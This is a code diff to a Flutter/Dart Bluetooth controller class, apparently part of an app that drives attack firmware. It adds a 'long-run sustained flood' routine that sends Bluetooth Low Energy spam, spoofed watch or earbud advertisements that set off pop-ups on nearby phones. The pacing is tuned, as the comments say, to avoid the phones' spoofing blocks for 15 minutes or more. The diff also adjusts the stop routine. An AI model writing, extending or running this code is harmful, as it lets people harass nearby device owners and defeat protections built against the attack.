@@ -4654,9 +4654,31 @@ class BleProvider extends ChangeNotifier {
     return true;
   }
 
-  /// Stop the pop-up flood (0x78).
+  /// Start the LONG-RUN sustained flood: apply the equilibrium pacing (tune 0x7A) then start
+  /// [attack] (watch-fixed 0x0B or earbud-fixed 0x07). Push-to-start; stop with stopBleSpam().
+  /// Params default to the bench-proven equilibrium: cast 3, dwell 4s, cooldown 45s, 50s burst /
+  /// 30s quiet — zero spoofing blocks sustained 15 min+ per fresh phone.
+  Future<bool> startLongRunSpam(int attack,
+      {int cast = 3, int dwellSec = 4, int cooldownSec = 45, int burstSec = 50, int quietSec = 30}) async {
+    await sendBinaryCommand(FirmwareBinaryProtocol.createBleSpamTuneCommand(
+      intervalMs: 20, cast: cast, appleVariant: 0, dwellSec: dwellSec,
+      cooldownSec: cooldownSec, burstSec: burstSec, quietSec: quietSec));
+    await Future.delayed(const Duration(milliseconds: 250));
+    await sendBinaryCommand(FirmwareBinaryProtocol.createBleSpamStartCommand(attack));
+    bleSpamRunning = true;
+    bleSpamAttack = attack;
+    spamRunning = false;
+    notifyListeners();
+    return true;
+  }
+
+  /// Stop the pop-up flood (0x78). Also clears duty-cycle pacing (tune burst/quiet = 0) so a
+  /// later plain preset flood runs continuously instead of inheriting the long-run pacing.
   Future<void> stopBleSpam() async {
     await sendBinaryCommand(FirmwareBinaryProtocol.createBleSpamStopCommand());
+    // reset pacing to continuous (0 = leave the other knobs unchanged; burst/quiet set to 0)
+    await sendBinaryCommand(FirmwareBinaryProtocol.createBleSpamTuneCommand(
+      intervalMs: 0, cast: 0, appleVariant: 0, dwellSec: 0, cooldownSec: 0, burstSec: 0, quietSec: 0));
     bleSpamRunning = false; // optimistic: the device stops immediately
     notifyListeners();
   }
